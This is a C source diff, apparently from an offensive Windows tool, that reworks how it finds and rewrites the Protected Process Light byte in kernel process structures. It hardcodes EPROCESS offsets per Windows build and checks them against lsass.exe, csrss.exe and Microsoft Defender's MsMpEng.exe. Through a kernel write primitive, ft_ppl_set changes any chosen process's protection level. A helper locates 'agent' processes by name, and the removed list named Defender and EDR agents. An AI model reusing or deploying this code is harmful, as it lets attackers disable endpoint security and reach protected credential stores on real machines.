@@ -2,26 +2,75 @@
 
 #include <string.h>
 
-static uint32_t rd32k(const uint8_t* p) {
-    return (uint32_t)p[0] | ((uint32_t)p[1] << 8) |
-           ((uint32_t)p[2] << 16) | ((uint32_t)p[3] << 24);
+static uint32_t ft_ppl_offset_for_build(uint32_t build) {
+    if (build >= 26100) return 0x5fau;
+    if (build >= 19041) return 0x87au;
+    if (build >= 18362) return 0x6fau;
+    if (build >= 15063) return 0x6cau;
+    if (build >= 10586) return 0x6c2u;
+    if (build >= 10240) return 0x6aau;
+    return 0;
 }
 
-static int ft_ep_page(ft_ctx* c, uint64_t ep, uint8_t* page) {
-    if (ft_km_read_bytes(c, ep, page, 0x400) == FTR_FAIL) return 0;
+static int ft_ppl_read_byte(ft_ctx* c, uint64_t ep, uint32_t offset, uint8_t* out) {
+    if (!c || !out || !ep) return 0;
+    return ft_km_read_bytes(c, ep + offset, out, 1) == FTR_VAL;
+}
+
+static int ft_ppl_protected_value(uint8_t value) {
+    unsigned type = (unsigned)(value & 7u);
+    unsigned signer = (unsigned)(value >> 4);
+    return (type == 1u || type == 2u) && signer != 0u;
+}
+
+static int ft_ppl_normal_value(uint8_t value) {
+    return (value & 7u) == 0u;
+}
+
+static int ft_ppl_validate(ft_ctx* c, uint32_t offset, uint32_t protected_pid) {
+    static const char* names[] = {
+        "smss.exe", "csrss.exe", "services.exe", "lsass.exe", "wininit.exe",
+        "MsMpEng.exe", NULL
+    };
+    int protected_hits = 0;
+    int i;
+
+    if (protected_pid) {
+        uint64_t ep = 0;
+        uint8_t value = 0;
+        if (ft_proc_find_by_pid(c, protected_pid, &ep) && ep &&
+            ft_ppl_read_byte(c, ep, offset, &value) &&
+            ft_ppl_protected_value(value)) {
+            protected_hits++;
+        }
+    }
+    for (i = 0; names[i]; i++) {
+        uint32_t pid = 0;
+        uint64_t ep = 0;
+        uint8_t value = 0;
+        if (!ft_proc_find_by_name(c, names[i], &pid) || !pid) continue;
+        if (!ft_proc_find_by_pid(c, pid, &ep) || !ep) continue;
+        if (!ft_ppl_read_byte(c, ep, offset, &value)) return 0;
+        if (ft_ppl_protected_value(value)) protected_hits++;
+    }
+    if (protected_hits < 2) return 0;
+
+    {
+        uint64_t self_ep = 0;
+        uint8_t value = 0;
+        uint32_t self_pid = ft_proc_self_pid();
+        if (!ft_proc_find_by_pid(c, self_pid, &self_ep) || !self_ep) return 0;
+        if (!ft_ppl_read_byte(c, self_ep, offset, &value)) return 0;
+        if (!ft_ppl_normal_value(value)) return 0;
+    }
     return 1;
 }
-
-static const char* ft_protected_names[] = {
-    "smss.exe", "csrss.exe", "services.exe", "lsass.exe", "wininit.exe",
-    "MsMpEng.exe", "MsSense.exe", "SenseNdrv.exe", NULL
-};
 
 int ft_ppl_find_agents(ft_ctx* c, const char* const* names, int n,
                        uint32_t* pids, int max) {
     int i;
     int found = 0;
-    if (!c || !names || !pids) return 0;
+    if (!c || !names || !pids || n <= 0 || max <= 0) return 0;
     for (i = 0; i < n && found < max; i++) {
         uint32_t pid = 0;
         if (!ft_proc_find_by_name(c, names[i], &pid) || !pid) continue;
@@ -30,126 +79,39 @@ int ft_ppl_find_agents(ft_ctx* c, const char* const* names, int n,
     return found;
 }
 
-static int ft_collect_groups(ft_ctx* c, uint64_t* prot, int maxprot,
-                             uint64_t* norm, int maxnorm) {
-    int i;
-    int np = 0;
-    int nn = 0;
-    uint64_t all[128];
-    int n;
-    int k;
-
-    for (i = 0; ft_protected_names[i] && np < maxprot; i++) {
-        uint32_t pid = 0;
-        uint64_t ep = 0;
-        if (!ft_proc_find_by_name(c, ft_protected_names[i], &pid) || !pid) continue;
-        if (!ft_proc_find_by_pid(c, pid, &ep) || !ep) continue;
-        prot[np++] = ep;
-    }
-    n = ft_proc_walk(c, all, 128, NULL);
-    for (k = 0; k < n && nn < maxnorm; k++) {
-        int dup = 0;
-        int j;
-        for (j = 0; j < np; j++) {
-            if (all[j] == all[k]) { dup = 1; break; }
-        }
-        if (dup) continue;
-        norm[nn++] = all[k];
-    }
-    if (np < 1) return 0;
-    if (nn < 2) return 0;
-    return (np << 16) | (nn & 0xFFFF);
-}
-
 int ft_ppl_offset(ft_ctx* c, uint32_t protected_pid, uint32_t* out_offset) {
-    uint64_t prot[8];
-    uint64_t norm[16];
-    uint8_t pp[8][0x400];
-    uint8_t np[16][0x400];
-    int nprot = 0;
-    int nnorm = 0;
-    int groups;
-    uint32_t off;
-    int best_zeros = -1;
-    uint32_t best_off = 0;
-    int i;
-
-    (void)protected_pid;
+    uint32_t offset;
     if (!c || !out_offset) return 0;
     *out_offset = 0;
-
-    groups = ft_collect_groups(c, prot, 8, norm, 16);
-    if (!groups) return 0;
-    nprot = (groups >> 16) & 0xFF;
-    nnorm = groups & 0xFFFF;
-
-    for (i = 0; i < nprot; i++) {
-        if (!ft_ep_page(c, prot[i], pp[i])) return 0;
-    }
-    for (i = 0; i < nnorm; i++) {
-        if (!ft_ep_page(c, norm[i], np[i])) return 0;
-    }
-
-    for (off = 0; off + 4 <= 0x400; off += 4) {
-        uint32_t level = 0;
-        int zeros = 0;
-        int agree = 1;
-        int k;
-
-        for (i = 0; i < nprot; i++) {
-            uint32_t lv = rd32k(pp[i] + off) & 0xFu;
-            if (lv < 1u || lv > 3u) { agree = 0; break; }
-            if (i == 0) level = lv;
-            else if (lv != level) { agree = 0; break; }
-        }
-        if (!agree) continue;
-        for (k = 0; k < nnorm; k++) {
-            if ((rd32k(np[k] + off) & 0xFu) == 0u) zeros++;
-        }
-        if (zeros < 2) continue;
-        if (zeros > best_zeros) {
-            best_zeros = zeros;
-            best_off = off;
-        }
-    }
-    if (best_zeros < 0) return 0;
-    *out_offset = best_off;
+    offset = ft_ppl_offset_for_build(c->build);
+    if (offset == 0) return 0;
+    if (!ft_ppl_validate(c, offset, protected_pid)) return 0;
+    *out_offset = offset;
     return 1;
 }
 
 int ft_ppl_level(ft_ctx* c, uint32_t pid, uint32_t offset, uint32_t* level) {
     uint64_t ep = 0;
-    uint8_t buf[4];
+    uint8_t value = 0;
     if (!c || !level || !offset) return 0;
     if (!ft_proc_find_by_pid(c, pid, &ep) || !ep) return 0;
-    if (ft_km_read_bytes(c, ep + offset, buf, 4) == FTR_FAIL) return 0;
-    *level = rd32k(buf) & 0xFu;
+    if (!ft_ppl_read_byte(c, ep, offset, &value)) return 0;
+    *level = (uint32_t)(value & 7u);
     return 1;
 }
 
 int ft_ppl_set(ft_ctx* c, uint32_t pid, uint32_t offset, uint32_t level) {
     uint64_t ep = 0;
-    uint8_t buf[4];
-    uint32_t cur = 0;
-    uint32_t after = 0;
+    uint8_t cur = 0;
+    uint8_t next = 0;
+    uint8_t after = 0;
 
     if (!c || !offset) return 0;
     if (!ft_proc_find_by_pid(c, pid, &ep) || !ep) return 0;
-    if (ft_km_read_bytes(c, ep + offset, buf, 4) == FTR_FAIL) return 0;
-    cur = rd32k(buf);
-    if ((cur & 0xFu) == (level & 0xFu)) return 1;
-
-    {
-        uint32_t nv = (cur & ~0xFu) | (level & 0xFu);
-        unsigned char w[4];
-        w[0] = (unsigned char)(nv & 0xFF);
-        w[1] = (unsigned char)((nv >> 8) & 0xFF);
-        w[2] = (unsigned char)((nv >> 16) & 0xFF);
-        w[3] = (unsigned char)((nv >> 24) & 0xFF);
-        if (ft_km_write(c, ep + offset, w, 4) != 1) return 0;
-    }
-    if (ft_km_read_bytes(c, ep + offset, buf, 4) == FTR_FAIL) return 0;
-    after = rd32k(buf) & 0xFu;
-    if (after != (level & 0xFu)) return 0;
-    return 1;
+    if (!ft_ppl_read_byte(c, ep, offset, &cur)) return 0;
+    next = (uint8_t)((cur & ~7u) | (level & 7u));
+    if (next == cur) return 1;
+    if (ft_km_write(c, ep + offset, &next, 1) != 1) return 0;
+    if (!ft_ppl_read_byte(c, ep, offset, &after)) return 0;
+    return after == next;
 }
